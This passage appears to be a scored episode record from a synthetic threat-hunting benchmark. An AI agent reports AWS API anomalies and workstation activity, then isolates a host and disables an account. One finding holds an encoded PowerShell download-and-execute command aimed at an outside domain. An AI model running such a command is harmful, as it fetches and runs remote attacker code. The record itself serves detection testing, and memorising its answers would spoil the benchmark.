\"2026-01-08T11:30:00Z\"}]}\n{\"action\":\"answer\",\"findings\":[{\"event_time\":\"2026-01-08T10:00:00Z\",\"ho"
+  }
+ ],
+ "n_steps": 11,
+ "episode_wall_s": 274.15,
+ "first_gold_row_step": 2,
+ "containment": [
+  {
+   "step": 9,
+   "tool": "isolate_host",
+   "arg": "WS1"
+  },
+  {
+   "step": 10,
+   "tool": "disable_account",
+   "arg": "jdoe@acme.example"
+  }
+ ],
+ "final": {
+  "action": "answer",
+  "findings": [
+   {
+    "event_time": "2026-01-08T10:00:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:GetSessionToken (src_ip=203.0.113.7, mfa_present=True, mfa_value=False, aws_region=us-east-1, event_uid=api-needle-0)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T10:05:00Z",
+    "host": "WS1",
+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "iam:AttachUserPolicy (src_ip=203.0.113.7, mfa_present=False, mfa_value=None, aws_region=us-east-1, event_uid=api-needle-nomfa)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:AssumeRole (src_ip=203.0.113.7, mfa_present=True, mfa_value=False, aws_region=us-east-1, event_uid=api-needle-assumerole)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 5,
+  "matched": 3,
+  "k": 3,
+  "recall": 1.0,
+  "matched_strict": 3,
+  "recall_strict": 1.0,
+  "over_trigger": null,
+  "containment_calls": 2,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": false,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-08T17:38:59-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 1,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 133,
+ "started_at": "2026-12-08T18:00:24-0500"
+}
